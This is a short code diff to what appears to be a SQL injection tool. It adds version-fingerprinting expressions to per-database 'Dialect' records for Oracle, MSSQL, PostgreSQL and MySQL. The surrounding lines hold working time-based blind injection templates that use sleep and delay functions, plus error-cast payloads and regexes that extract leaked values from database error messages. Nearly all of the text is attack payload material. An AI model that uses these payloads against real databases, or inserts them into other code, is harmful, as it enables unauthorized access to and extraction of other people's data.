@@ -16,6 +16,7 @@ class Dialect:
     time_tmpl: str
     error_cast: str | None
     leak_re: str | None
+    version: str | None
 
     def concat(self, *parts: str) -> str:
         it = iter(parts)
@@ -37,6 +38,7 @@ ORACLE = Dialect(
     time_tmpl="'||(SELECT CASE WHEN ({cond}) THEN dbms_pipe.receive_message(('a'),{n}) ELSE NULL END FROM dual)",
     error_cast=None,
     leak_re=None,
+    version="(SELECT banner FROM v$version WHERE rownum=1)",
 )
 
 MSSQL = Dialect(
@@ -51,6 +53,7 @@ MSSQL = Dialect(
     time_tmpl="';IF ({cond}) WAITFOR DELAY '0:0:{n}'",
     error_cast="CAST(({expr}) AS int)",
     leak_re=r"converting the \w+ value '([^']*)' to data type",
+    version="@@version",
 )
 
 POSTGRES = Dialect(
@@ -65,6 +68,7 @@ POSTGRES = Dialect(
     time_tmpl="';SELECT CASE WHEN ({cond}) THEN pg_sleep({n}) ELSE pg_sleep(0) END",
     error_cast="CAST(({expr}) AS int)",
     leak_re=r'invalid input syntax for type \w+: "([^"]*)"',
+    version="version()",
 )
 
 MYSQL = Dialect(
@@ -79,6 +83,7 @@ MYSQL = Dialect(
     time_tmpl="' AND IF(({cond}),SLEEP({n}),0)",
     error_cast=None,
     leak_re=None,
+    version="@@version",
 )
 
 BY_NAME = {d.name: d for d in (ORACLE, MSSQL, POSTGRES, MYSQL)}
